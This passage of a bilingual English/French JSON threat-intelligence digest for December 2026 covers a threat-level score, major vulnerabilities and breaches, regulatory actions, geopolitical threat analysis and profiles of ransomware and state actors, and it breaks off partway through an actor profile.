@@ -1,0 +1,3084 @@
+{
+  "threat_level": {
+    "score": 5,
+    "label": {
+      "en": "Severe",
+      "fr": "Sévère"
+    },
+    "justification": {
+      "en": "The period combines an exceptional patch-pressure spike (98 vulnerability items in a single day, including an actively exploited Exchange OWA flaw, a CVSS 10.0 TeamViewer RCE chain, unauthenticated admin takeover in HPE Aruba COP and a CVSS 10.0 GitLab RCE) with confirmed exploitation of identity infrastructure: CISA added CVE-2026-80325 to KEV with a 7 December deadline, and an AI-assisted operator breached three organisations through Apereo CAS, stealing MFA seeds, Kerberos keytabs and SAML/OAuth signing keys. Data exposure reached industrial scale (DoorDash 2.74 billion email addresses, 153 million ID scans held by verification vendors, Woolworths 10.3M, UNHCR 660k, SOS Oxygène 710k, Mégalis Bretagne 76,600). Ransomware activity remained sustained and opaque (Payoutsking, Deadlock, Vortex, The Cabal, RedWire), while Russia's hybrid sabotage campaign in the Baltics and a suspected North Korean intrusion into Greek government systems raised state-level risk. The score is capped below critical only because no destructive, multi-sector outage was confirmed during the window.",
+      "fr": "La période combine un pic exceptionnel de pression sur les correctifs (98 éléments de vulnérabilité en une journée, dont une faille Exchange OWA activement exploitée, une chaîne RCE TeamViewer CVSS 10.0, une prise de contrôle administratif non authentifiée dans HPE Aruba COP et une RCE GitLab CVSS 10.0) avec une exploitation confirmée de l'infrastructure d'identité : la CISA a inscrit CVE-2026-80325 au KEV avec échéance au 7 décembre, et un opérateur assisté par IA a compromis trois organisations via Apereo CAS, dérobant des seeds MFA, des keytabs Kerberos et des clés de signature SAML/OAuth. L'exposition de données atteint une échelle industrielle (DoorDash 2,74 milliards d'adresses e-mail, 153 millions de scans d'identité détenus par des prestataires de vérification, Woolworths 10,3 M, HCR 660 000, SOS Oxygène 710 000, Mégalis Bretagne 76 600). L'activité rançongicielle reste soutenue et opaque (Payoutsking, Deadlock, Vortex, The Cabal, RedWire), tandis que la campagne de sabotage hybride russe dans les pays baltes et une intrusion nord-coréenne suspectée dans les systèmes gouvernementaux grecs élèvent le risque étatique. Le score reste sous le niveau critique faute d'interruption destructive multi-sectorielle confirmée sur la fenêtre."
+    },
+    "_triggers": [
+      "+2 — 1 CVE(s) CISA KEV",
+      "+4 — 17 CVE(s) CVSS ≥ 9.0",
+      "+4 — 2 acteur(s) étatique(s)",
+      "+3 — 4 opérateur(s) ransomware",
+      "+1 — ≥ 3 acteurs distincts actifs",
+      "+3 — 5 breach(es) ≥ 100k enregistrements",
+      "+2 — secteurs critiques ciblés : Critical_Infrastructure, Government_and_Defense",
+      "+2 — TTP destructive (T1485 Wiper / T0814 ICS Control)",
+      "+1 — 32 TTPs distinctes"
+    ]
+  },
+  "executive_summary": {
+    "en": "Week 2 of December 2026 opens under maximum patch pressure: 98 vulnerability items in a single day, including an actively exploited Microsoft Exchange OWA cross-site scripting flaw (CVE-2026-145693, CVSS 9.3) that will remain permanently unfixed on out-of-support Exchange 2016/2019, a CVSS 10.0 TeamViewer RCE chain, unauthenticated administrative takeover in HPE Aruba Networking Central On-Premises (CVE-2026-137285), hard-coded-key impersonation in MaxKey (CVE-2026-96783) and a CVSS 10.0 GitLab RCE. CISA added CVE-2026-80325 (identity and API management platforms) to KEV with a 7 December deadline, confirming that identity infrastructure — not endpoints — is now the primary intrusion surface. That thesis is reinforced by the Apereo CAS campaign, where an AI-assisted operator chained an unpatched SpEL injection to steal MFA seeds, Kerberos keytabs and SAML/OAuth signing keys from three organisations, and by the theft of HashiCorp Terraform/Vault release-signing keys from CI. Data exposure reached industrial scale: DoorDash (2.74 billion email addresses), identity-verification vendors holding 153 million licence scans, Woolworths (10.3M), UNHCR (660k, including 140k health records), SOS Oxygène (710k) and Mégalis Bretagne (76,600 public-sector accounts with password hashes). Ransomware remained fragmented and opaque: Payoutsking (139 victims, no affiliates, Tox-only), Deadlock (Mandom Malaysia), Vortex (Meridian Bioscience), The Cabal (Nestlé) and the new healthcare-focused RedWire. Geopolitically, Russia's hybrid campaign escalated — Estonia closed its border after GRU-linked arson attempts on Threod Systems and Milrem Robotics — while Athens examined a North Korean trail in its government intrusion. Finally, AI-driven cryptanalysis forced the P-256 deprecation timeline forward to March 2027.",
+    "fr": "La deuxième semaine de décembre 2026 s'ouvre sous une pression maximale sur les correctifs : 98 éléments de vulnérabilité en une seule journée, dont une faille XSS activement exploitée dans Microsoft Exchange OWA (CVE-2026-145693, CVSS 9,3) qui restera définitivement non corrigée sur les Exchange 2016/2019 hors support, une chaîne RCE TeamViewer CVSS 10,0, une prise de contrôle administratif non authentifiée dans HPE Aruba Networking Central On-Premises (CVE-2026-137285), une usurpation par clé codée en dur dans MaxKey (CVE-2026-96783) et une RCE GitLab CVSS 10,0. La CISA a inscrit CVE-2026-80325 (plateformes de gestion d'identité et d'API) au KEV avec échéance au 7 décembre, confirmant que l'infrastructure d'identité — et non les postes de travail — constitue désormais la surface d'intrusion principale. Cette thèse est renforcée par la campagne Apereo CAS, où un opérateur assisté par IA a enchaîné une injection SpEL non corrigée pour dérober des seeds MFA, des keytabs Kerberos et des clés de signature SAML/OAuth auprès de trois organisations, ainsi que par le vol des clés de signature des releases Terraform/Vault de HashiCorp dans la CI. L'exposition de données atteint une échelle industrielle : DoorDash (2,74 milliards d'adresses e-mail), les prestataires de vérification d'identité détenant 153 millions de scans de permis, Woolworths (10,3 M), le HCR (660 000, dont 140 000 dossiers de santé), SOS Oxygène (710 000) et Mégalis Bretagne (76 600 comptes publics avec empreintes de mots de passe). Le rançongiciel reste fragmenté et opaque : Payoutsking (139 victimes, sans affiliés, Tox uniquement), Deadlock (Mandom Malaisie), Vortex (Meridian Bioscience), The Cabal (Nestlé) et le nouveau RedWire centré sur la santé. Géopolitiquement, la campagne hybride russe s'intensifie — l'Estonie ferme sa frontière après des tentatives d'incendie liées au GRU contre Threod Systems et Milrem Robotics — tandis qu'Athènes examine une piste nord-coréenne dans son intrusion gouvernementale. Enfin, la cryptanalyse assistée par IA a avancé l'échéance de dépréciation de P-256 à mars 2027."
+  },
+  "regulatory": {
+    "analyse": {
+      "en": "Three enforcement signals dominate the period. First, the ICO's £14.4M Reddit fine became final after the company dropped its appeal, establishing that UK GDPR and the Children's Code are now sanctionatory in practice: absence of a lawful basis for processing minors' data is penalised regardless of what the terms of service claim. Security teams must treat age assurance and DPIA coverage for minors as auditable controls, not policy statements. Second, the FATF kept Lebanon on its grey list after the 2026 action-plan deadline was missed, with the EU's 2025 high-risk listing compounding correspondent-banking friction — a direct compliance burden for financial institutions handling Lebanese counterparties and a reminder that AML/CFT deficiencies translate into cyber-fraud exposure through untraceable cash and cross-border flows. Third, Singapore's MAS-licensed payment institution iChange suspended card, wallet and remittance services after unauthorised database access, illustrating how supervisory expectations on segregation of client funds, master-password rotation and independent forensics are now tested in live incidents. Alongside these, the French prosecution of an influencer for abuse of trust signals growing judicial scrutiny of influence-driven fraud, and the EDRi-published 2027 calendar (DRIF27, EuroDIG Bern, EU Open Source Policy Summit) flags where software-supply-chain and digital-sovereignty obligations will be shaped next. The common thread: regulators are converging on identity, minors' data, payment integrity and supply-chain transparency — the same surfaces attackers exploited this week.",
+      "fr": "Trois signaux répressifs dominent la période. D'abord, l'amende de 14,4 M£ infligée à Reddit par l'ICO est devenue définitive après l'abandon de l'appel, établissant que le UK GDPR et le Children's Code sont désormais réellement sanctionnatoires : l'absence de base légale pour le traitement des données de mineurs est pénalisée indépendamment de ce qu'affirment les conditions d'utilisation. Les équipes sécurité doivent traiter la vérification d'âge et la couverture DPIA des mineurs comme des contrôles auditables, non comme des déclarations de principe. Ensuite, le GAFI a maintenu le Liban sur sa liste grise après l'échec de l'échéance 2026 du plan d'action, l'inscription du pays sur la liste européenne à haut risque de 2025 aggravant les frictions bancaires correspondantes — une charge de conformité directe pour les institutions financières traitant avec des contreparties libanaises, et un rappel que les défaillances LBC/FT se traduisent en exposition à la fraude via des flux non traçables. Enfin, l'établissement de paiement singapourien iChange, licencié par la MAS, a suspendu ses services de carte, de wallet et de transfert après un accès non autorisé à ses bases de données, illustrant que les attentes prudentielles en matière de ségrégation des fonds clients, de rotation des mots de passe maîtres et d'expertise forensique indépendante sont désormais testées en incident réel. Parallèlement, la judiciarisation en France des pratiques d'influence pour abus de confiance signale une vigilance accrue sur la fraude exploitant la notoriété, et le calendrier 2027 publié par EDRi (DRIF27, EuroDIG à Berne, EU Open Source Policy Summit) indique où se dessineront les futures obligations de chaîne d'approvisionnement logicielle et de souveraineté numérique. Le fil conducteur : les régulateurs convergent sur l'identité, les données des mineurs, l'intégrité des paiements et la transparence de la chaîne d'approvisionnement — précisément les surfaces exploitées cette semaine."
+    },
+    "events": [
+      {
+        "title": {
+          "en": "ICO £14.4M fine against Reddit becomes final after appeal withdrawn",
+          "fr": "L'amende de 14,4 M£ de l'ICO contre Reddit devient définitive après retrait de l'appel"
+        },
+        "issuing_body": "Information Commissioner's Office (ICO)",
+        "date": "2026-12-08",
+        "jurisdiction": {
+          "region": "UK",
+          "countries": [
+            "GB"
+          ]
+        },
+        "type": "Fine",
+        "status": "Active",
+        "reference": "UK GDPR Art. 6 & 35; Age Appropriate Design Code (Children's Code)",
+        "affected_sectors": [
+          "Media_and_Communication",
+          "Technology_and_Telecom"
+        ],
+        "description": {
+          "en": "Reddit abandoned its appeal against the £14.4M (≈$19M) penalty imposed in February 2026 for processing children's data without a lawful basis, failing to conduct a pre-January-2025 risk assessment and lacking a dedicated DPIA for minors. The ICO's position — that a platform cannot leave the door open to children and then claim they were not supposed to enter — makes age assurance and DPIA coverage auditable obligations for any service reachable by minors.",
+          "fr": "Reddit a renoncé à son appel contre l'amende de 14,4 M£ (≈19 M$) infligée en février 2026 pour traitement de données d'enfants sans base légale, absence d'analyse de risque avant janvier 2025 et absence de DPIA dédiée aux mineurs. La position de l'ICO — on ne peut laisser la porte ouverte aux enfants puis affirmer qu'ils n'étaient pas censés entrer — fait de la vérification d'âge et de la couverture DPIA des obligations auditables pour tout service accessible aux mineurs."
+        },
+        "source_url": "https://therecord.media/reddit-online-safety-uk-fine"
+      },
+      {
+        "title": {
+          "en": "FATF maintains Lebanon on grey list after missed 2026 action-plan deadline",
+          "fr": "Le GAFI maintient le Liban sur la liste grise après l'échec de l'échéance 2026"
+        },
+        "issuing_body": "FATF / GAFI",
+        "date": "2026-12-08",
+        "jurisdiction": {
+          "region": "Global",
+          "countries": [
+            "LB",
+            "AE"
+          ]
+        },
+        "type": "Enforcement_Action",
+        "status": "Active",
+        "reference": "FATF Recommendation 19 / EU high-risk third-country list (2025)",
+        "affected_sectors": [
+          "Finance",
+          "Business_Services"
+        ],
+        "description": {
+          "en": "Lebanon failed to meet the 2026 deadline of its ten-point FATF action plan, with none of the eleven operational assessment areas meeting the minimum threshold in 2023; the UAE's faster exit (February 2024) is cited as a benchmark. The EU's 2025 high-risk listing compounds the effect through enhanced due diligence on correspondent banking, harder cross-border transfers and investor reluctance — a direct compliance and fraud-exposure burden for financial institutions.",
+          "fr": "Le Liban n'a pas tenu l'échéance 2026 de son plan d'action GAFI en dix points, aucun des onze volets opérationnels n'atteignant la note minimale en 2023 ; la sortie plus rapide des Émirats (février 2024) sert de référence. L'inscription du pays sur la liste européenne à haut risque en 2025 amplifie l'effet via une vigilance renforcée des banques correspondantes, des transferts transfrontaliers plus difficiles et la frilosité des investisseurs — une charge de conformité et d'exposition à la fraude directe pour les institutions financières."
+        },
+        "source_url": "https://www.portail-ie.fr/univers/influence-lobbying-et-guerre-de-linformation/2026/le-liban-face-a-la-liste-grise-du-gafi-lexemple-emirati-comme-boussole/"
+      },
+      {
+        "title": {
+          "en": "MAS-licensed payment institution iChange suspends services after unauthorised database access",
+          "fr": "L'établissement de paiement iChange, licencié par la MAS, suspend ses services après un accès non autorisé à ses bases"
+        },
+        "issuing_body": "Monetary Authority of Singapore (MAS) / Intraco-iChange",
+        "date": "2026-12-08",
+        "jurisdiction": {
+          "region": "Asia-Pacific",
+          "countries": [
+            "SG"
+          ]
+        },
+        "type": "Enforcement_Action",
+        "status": "Active",
+        "reference": "Payment Services Act 2019 (Singapore)",
+        "affected_sectors": [
+          "Finance",
+          "Technology_and_Telecom"
+        ],
+        "description": {
+          "en": "iChange, a major payment institution 64.6% owned by Intraco, halted card, wallet and remittance services after its infrastructure provider reported unauthorised server access on 4 December 2026, then rotated master database passwords and appointed an independent forensic expert. The case tests supervisory expectations on segregation of client funds, secret rotation and incident transparency for licensed payment institutions.",
+          "fr": "iChange, établissement de paiement majeur détenu à 64,6 % par Intraco, a arrêté ses services de carte, de wallet et de transfert après que son prestataire d'infrastructure a signalé un accès non autorisé le 4 décembre 2026, avant de faire tourner les mots de passe maîtres des bases et de désigner un expert forensique indépendant. Le cas éprouve les attentes prudentielles en matière de ségrégation des fonds clients, de rotation des secrets et de transparence des incidents pour les établissements licenciés."
+        },
+        "source_url": "https://www.channelnewsasia.com/singapore/ichange-card-services-cybersecurity-payments-6609166"
+      },
+      {
+        "title": {
+          "en": "French court tries influencer Dylan Thiry for abuse of trust",
+          "fr": "Le tribunal français juge l'influenceur Dylan Thiry pour abus de confiance"
+        },
+        "issuing_body": "French criminal jurisdiction (preliminary investigation)",
+        "date": "2026-12-08",
+        "jurisdiction": {
+          "region": "France",
+          "countries": [
+            "FR"
+          ]
+        },
+        "type": "Court_Ruling",
+        "status": "Under_Review",
+        "reference": "Code pénal — abus de confiance (Art. 314-1)",
+        "affected_sectors": [
+          "Media_and_Communication",
+          "Retail_and_Consumer"
+        ],
+        "description": {
+          "en": "The trial of influencer Dylan Thiry for abuse of trust, based on a preliminary investigation, signals growing judicial scrutiny of influence-driven commercial operations, fundraising and investment promises. For security teams this intersects directly with social-engineering and fraud risk exploiting public notoriety, and argues for monitoring influencer-mediated campaigns impersonating brands.",
+          "fr": "Le procès de l'influenceur Dylan Thiry pour abus de confiance, sur la base d'une enquête préliminaire, signale une judiciarisation croissante des opérations commerciales, collectes de fonds et promesses d'investissement portées par des influenceurs. Pour les équipes sécurité, cela recoupe directement les risques d'ingénierie sociale et de fraude exploitant la notoriété publique, et plaide pour une surveillance des campagnes d'usurpation de marque relayées par des influenceurs."
+        },
+        "source_url": "https://www.lemonde.fr/pixels/article/2026/12/07/proces-de-dylan-thiry-ce-que-dit-l-enquete-preliminaire-visant-l-influenceur-juge-pour-abus-de-confiance_6819100_4408996.html"
+      },
+      {
+        "title": {
+          "en": "EDRi publishes 2027 digital-governance calendar including EU Open Source Policy Summit",
+          "fr": "EDRi publie le calendrier 2027 de la gouvernance numérique, dont l'EU Open Source Policy Summit"
+        },
+        "issuing_body": "EDRi / EuroDIG Secretariat / European Commission (DG CNECT)",
+        "date": "2026-12-08",
+        "jurisdiction": {
+          "region": "EU",
+          "countries": [
+            "BE",
+            "CH",
+            "DE"
+          ]
+        },
+        "type": "Proposal",
+        "status": "Proposed",
+        "reference": "EU Open Source Strategy; EuroDIG 2027; DRIF27",
+        "affected_sectors": [
+          "Technology_and_Telecom",
+          "Business_Services",
+          "Nonprofit_and_NGO"
+        ],
+        "description": {
+          "en": "Four 2027 events (DRIF27, EuroDIG in Bern, re:publica Berlin, EU Open Source Policy Summit) frame where digital-sovereignty, public-procurement leverage and open-source sustainability obligations will be shaped. For CTI and regulatory-watch teams these venues are early-warning channels on future software-supply-chain duties rather than sources of compromise indicators.",
+          "fr": "Quatre événements 2027 (DRIF27, EuroDIG à Berne, re:publica Berlin, EU Open Source Policy Summit) dessinent les enceintes où se formuleront les obligations de souveraineté numérique, de levier des marchés publics et de durabilité de l'open source. Pour les équipes CTI et de veille réglementaire, ces enceintes sont des canaux d'anticipation normative sur les futures obligations de chaîne d'approvisionnement logicielle, non des sources d'indicateurs de compromission."
+        },
+        "source_url": "https://edri.org/take-action/events/eu-open-source-policy-summit-2027/"
+      }
+    ]
+  },
+  "threats_actors": {
+    "geographic_analyse": [
+      {
+        "geographic_zone_name": {
+          "en": "Russia",
+          "fr": "Russie"
+        },
+        "geographic_zone_strategic_analyse": {
+          "en": "Moscow's hybrid campaign against Europe moved from influence to physical sabotage. On 1 December 2026 Estonia closed its five land border crossings with Russia for at least six months after a foiled arson attempt against the Threod Systems drone plant near Tallinn — attributed by Tallinn to GRU military intelligence — and an earlier August fire attack on Milrem Robotics, a supplier of unmanned ground vehicles to Ukraine. RUSI notes the structural blind spot: suspects in both attacks were reportedly Latvian residents while the Latvian-Russian border stayed open, so the Estonian measure displaces rather than solves the problem. Reported data show Russia-linked sabotage incidents up 16%, arson doubled and explosive attacks nearly tripled. In parallel, MI6 chief Blaise Metreweli warned in Doha that AI amplifies every hostile act — larger, faster, more personalised — with Russia massively increasing its disinformation budget, and dismissed as 'totally false' a leaked-call narrative about UK and French leaders plotting to seize Kaliningrad, a textbook influence operation followed by joint Downing Street and Élysée denials.",
+          "fr": "La campagne hybride de Moscou contre l'Europe est passée de l'influence au sabotage physique. Le 1er décembre 2026, l'Estonie a fermé ses cinq points de passage terrestres avec la Russie pour au moins six mois après une tentative d'incendie déjouée contre l'usine de drones Threod Systems près de Tallinn — attribuée par Tallinn au renseignement militaire russe (GRU) — et une attaque incendiaire antérieure en août contre Milrem Robotics, fournisseur de véhicules sans pilote à l'Ukraine. RUSI souligne l'angle mort structurel : les suspects des deux attaques seraient des résidents lettons alors que la frontière lettone-russe est restée ouverte, la mesure estonienne déplaçant le problème plus qu'elle ne le résout. Les données citées montrent une hausse de 16 % des incidents de sabotage liés à la Russie, des incendies criminels doublés et des attaques à charge explosive presque triplées. En parallèle, la cheffe du MI6 Blaise Metreweli a averti à Doha que l'IA amplifie chaque acte hostile — plus grand, plus rapide, plus personnalisé — la Russie augmentant massivement son budget de désinformation, et a qualifié de « totalement fausse » la narrative d'un appel divulgué montrant les dirigeants britannique et français complotant pour saisir Kaliningrad, opération d'influence caractéristique suivie d'un démenti conjoint de Downing Street et de l'Élysée."
+        }
+      },
+      {
+        "geographic_zone_name": {
+          "en": "North Korea",
+          "fr": "Corée du Nord"
+        },
+        "geographic_zone_strategic_analyse": {
+          "en": "Athens confirmed on 4 December 2026 an intrusion into the systems of the General Secretariat for Information Systems and Digital Governance, with two possible entry points under review — including an unconfirmed Java software vulnerability — and data-copying tools found on compromised systems. Greek cybersecurity officials described tools already used by North Korean actors as a preliminary lead, with EYP and the national cybersecurity authority investigating, and a scenario of information collection ahead of future financial fraud is being examined. The case extends Pyongyang's operational perimeter beyond crypto-finance and defence into EU/NATO government systems, and confirms the monetisation trend that blurs espionage and cybercrime.",
+          "fr": "Athènes a confirmé le 4 décembre 2026 une intrusion dans les systèmes du Secrétariat général aux systèmes d'information et à la gouvernance numérique, avec deux points d'entrée possibles à l'étude — dont une vulnérabilité Java non établie — et des programmes de copie d'informations retrouvés sur les systèmes compromis. Les responsables grecs de la cybersécurité ont qualifié d'indice préliminaire la présence d'outils déjà employés par des acteurs nord-coréens, l'EYP et l'autorité nationale de cybersécurité enquêtant, et un scénario de collecte d'informations en vue de fraudes financières futures est examiné. Le cas étend le périmètre opérationnel de Pyongyang au-delà de la crypto-finance et de la défense vers des systèmes gouvernementaux UE/OTAN, et confirme la tendance à la monétisation qui brouille espionnage et cybercriminalité."
+        }
+      },
+      {
+        "geographic_zone_name": {
+          "en": "Iran",
+          "fr": "Iran"
+        },
+        "geographic_zone_strategic_analyse": {
+          "en": "No direct Iranian cyber operation was documented in this window, but the regional conflict framing matters for CTI: renewed hostilities involving Iran, Gaza, Lebanon and Gulf monarchies targeted by Houthis, with Iranian retaliation, threaten the Strait of Hormuz and Bab el-Mandeb. Gulf states must arbitrate between dependence on US security guarantees and the search for autonomy while protecting long-term economic projects — a posture that historically correlates with intensified espionage against energy, maritime and defence supply chains, and with influence operations against European multilateral positions.",
+          "fr": "Aucune opération cyber iranienne directe n'a été documentée sur cette fenêtre, mais le cadrage conflictuel régional compte pour la CTI : la conflictualité renouvelée impliquant l'Iran, Gaza, le Liban et des monarchies du Golfe ciblées par les houthis, avec représailles iraniennes, menace les détroits d'Ormuz et de Bab El-Mandeb. Les États du Golfe doivent arbitrer entre dépendance aux garanties de sécurité américaines et recherche d'autonomie tout en protégeant leurs projets économiques de long terme — posture historiquement corrélée à une intensification de l'espionnage contre les chaînes énergie, maritime et défense, et à des opérations d'influence contre les positions multilatérales européennes."
+        }
+      },
+      {
+        "geographic_zone_name": {
+          "en": "Other",
+          "fr": "Autre"
+        },
+        "geographic_zone_strategic_analyse": {
+          "en": "Southeast Asia remains the industrial base of transnational fraud. Operation Blackout's third Disruption Week in Bangkok — FBI, Thai police, Silent Push, Meta and partners — produced 54 arrests in Thailand and Taiwan, $8.6M in frozen cryptocurrency, connectivity disruption affecting 45 scam centres, a 46% drop in active IPs across 4,036 domains and 200,000 Meta accounts disabled; Burmese authorities were absent from coordination. The model is infrastructure denial rather than permanent dismantlement, and operators can relocate. Separately, Switzerland's September 2026 vote (70.16% against constitutionalising neutrality) and Georgia's frozen EU accession illustrate how political ambiguity in third countries creates permissive environments for surveillance, disinformation and intelligence collection against NGOs, media and Western partners.",
+          "fr": "L'Asie du Sud-Est reste la base industrielle de la fraude transnationale. La troisième Disruption Week d'Operation Blackout à Bangkok — FBI, police thaïlandaise, Silent Push, Meta et partenaires — a produit 54 arrestations en Thaïlande et à Taïwan, 8,6 M$ de cryptomonnaies gelés, une perturbation de connectivité touchant 45 centres d'arnaque, une baisse de 46 % des IP actives sur 4 036 domaines et 200 000 comptes Meta désactivés ; les autorités birmanes étaient absentes de la coordination. Le modèle relève du déni d'infrastructure plutôt que du démantèlement permanent, et les opérateurs peuvent se relocaliser. Par ailleurs, le vote suisse de septembre 2026 (70,16 % contre la constitutionnalisation de la neutralité) et le gel de l'adhésion géorgienne à l'UE illustrent comment l'ambiguïté politique de pays tiers crée des environnements permissifs pour la surveillance, la désinformation et la collecte de renseignement contre les ONG, les médias et les partenaires occidentaux."
+        }
+      },
+      {
+        "geographic_zone_name": {
+          "en": "United States",
+          "fr": "États-Unis"
+        },
+        "geographic_zone_strategic_analyse": {
+          "en": "Washington is shaping the defensive agenda through two levers. CISA added CVE-2026-80325 (identity and API management platforms) to KEV with a 7 December remediation deadline, and the NSA publicly urged acceleration of post-quantum migration after Anthropic and OpenAI confirmed AI-discovered mathematical weaknesses in deployed cryptosystems. Reuters also reported that the NSA is considering restrictions on AI-assisted cryptographic research — a signal that offensive cryptanalytic capability is now treated as a state asset, with consequences for information sharing between governments and private researchers.",
+          "fr": "Washington façonne l'agenda défensif via deux leviers. La CISA a inscrit CVE-2026-80325 (plateformes de gestion d'identité et d'API) au KEV avec une échéance de remédiation au 7 décembre, et la NSA a publiquement appelé à accélérer la migration post-quantique après que Anthropic et OpenAI ont confirmé des faiblesses mathématiques découvertes par IA dans des cryptosystèmes déployés. Reuters rapporte également que la NSA envisagerait des restrictions sur la recherche cryptographique assistée par IA — signe que la capacité cryptanalytique offensive est désormais traitée comme un actif étatique, avec des conséquences sur le partage d'information entre gouvernements et chercheurs privés."
+        }
+      }
+    ],
+    "details": [
+      {
+        "threat_actor_name": "Payoutsking",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Ransomware",
+          "fr": "Rançongiciel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Industry_and_Manufacturing",
+            "Healthcare_and_Life_Sciences",
+            "Finance",
+            "Real_Estate_and_Construction",
+            "Technology_and_Telecom"
+          ],
+          "fr": [
+            "Industrie_et_Fabrication",
+            "Santé_et_Sciences_du_Vivant",
+            "Finance",
+            "Immobilier_et_Construction",
+            "Technologie_et_Télécom"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "United States",
+            "Europe"
+          ],
+          "fr": [
+            "États-Unis",
+            "Europe"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1486",
+          "T1657",
+          "T1567",
+          "T1583.001"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "139 leak-site publications, 3 in the last 7 days; closed non-RaaS model, no affiliates, Tox-only communications; ransom note readme_locker.txt; victims include Anning-Johnson, York Building Products, Turner, Washington Mills, NTN Bearing, Del Monte Foods, Proliance Surgeons, iLending, Florida East Coast Railway, Telia Norge"
+          ],
+          "fr": [
+            "139 publications sur le site de fuite, dont 3 sur les 7 derniers jours ; modèle fermé non-RaaS, sans affiliés, communications via Tox uniquement ; note de rançon readme_locker.txt ; victimes dont Anning-Johnson, York Building Products, Turner, Washington Mills, NTN Bearing, Del Monte Foods, Proliance Surgeons, iLending, Florida East Coast Railway, Telia Norge"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "Deadlock",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Ransomware",
+          "fr": "Rançongiciel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Retail_and_Consumer",
+            "Industry_and_Manufacturing"
+          ],
+          "fr": [
+            "Commerce_de_Détail_et_Consommation",
+            "Industrie_et_Fabrication"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "Malaysia",
+            "Japan",
+            "Asia-Pacific"
+          ],
+          "fr": [
+            "Malaisie",
+            "Japon",
+            "Asie-Pacifique"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1486",
+          "T1657"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Claim against Mandom (Malaysia) Sdn. Bhd, regional subsidiary of Japanese cosmetics group Mandom Corporation; leak site operational (2/2 up), no data volume or proof disclosed"
+          ],
+          "fr": [
+            "Revendication contre Mandom (Malaysia) Sdn. Bhd, filiale régionale du groupe japonais de cosmétiques Mandom Corporation ; site de fuite opérationnel (2/2 up), aucun volume ni preuve communiqué"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "Vortex",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Ransomware",
+          "fr": "Rançongiciel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Healthcare_and_Life_Sciences"
+          ],
+          "fr": [
+            "Santé_et_Sciences_du_Vivant"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "United States"
+          ],
+          "fr": [
+            "États-Unis"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1657",
+          "T1486"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Leak-site claim against Meridian Bioscience (medical diagnostics), publication status active (1/1 up); no sample, volume or intrusion vector provided"
+          ],
+          "fr": [
+            "Revendication sur site de fuite contre Meridian Bioscience (diagnostic médical), statut de publication actif (1/1 up) ; aucun échantillon, volume ni vecteur d'intrusion fourni"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "The Cabal",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Ransomware",
+          "fr": "Rançongiciel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Retail_and_Consumer",
+            "Industry_and_Manufacturing"
+          ],
+          "fr": [
+            "Commerce_de_Détail_et_Consommation",
+            "Industrie_et_Fabrication"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "Global"
+          ],
+          "fr": [
+            "Mondial"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1657",
+          "T1567"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Partial claim against Nestlé published on the group's leak site (1/1 up); nature and volume of data undisclosed, raising supplier-fraud and executive-targeting risk"
+          ],
+          "fr": [
+            "Revendication « Partial » contre Nestlé publiée sur le site de fuite du groupe (1/1 up) ; nature et volume des données non précisés, avec un risque de fraude fournisseur et de ciblage de dirigeants"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "RedWire",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Cybercriminal",
+          "fr": "Cybercriminel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Healthcare_and_Life_Sciences"
+          ],
+          "fr": [
+            "Santé_et_Sciences_du_Vivant"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "United States"
+          ],
+          "fr": [
+            "États-Unis"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1657",
+          "T1567",
+          "T1078"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Emerging group specifically targeting health-system information systems; no public IoCs yet, detection must rely on behavioural analytics on patient portals, billing systems and biomedical devices"
+          ],
+          "fr": [
+            "Groupe émergent ciblant spécifiquement les systèmes d'information d'établissements de santé ; aucun IOC public à ce stade, la détection doit reposer sur l'analytique comportementale des portails patients, systèmes de facturation et équipements biomédicaux"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "DPRK state-sponsored intrusion set (Lazarus/Andariel-linked tooling)",
+        "origin_country": "North Korea",
+        "type": {
+          "en": "Nation-state",
+          "fr": "État-nation"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Government_and_Defense",
+            "Finance"
+          ],
+          "fr": [
+            "Gouvernement_et_Défense",
+            "Finance"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "Greece",
+            "European Union"
+          ],
+          "fr": [
+            "Grèce",
+            "Union européenne"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1005",
+          "T1074",
+          "T1567"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Intrusion into the Greek General Secretariat for Information Systems and Digital Governance confirmed 4 December 2026; suspected Java application vulnerability, data-copying tools found, financial-fraud preparation scenario under review"
+          ],
+          "fr": [
+            "Intrusion dans les systèmes du Secrétariat général grec aux systèmes d'information et à la gouvernance numérique confirmée le 4 décembre 2026 ; vulnérabilité Java suspectée, outils de copie retrouvés, scénario de préparation de fraude financière à l'étude"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "GRU-linked sabotage operators (Unit 29155 pattern)",
+        "origin_country": "Russia",
+        "type": {
+          "en": "Nation-state",
+          "fr": "État-nation"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Industry_and_Manufacturing",
+            "Government_and_Defense"
+          ],
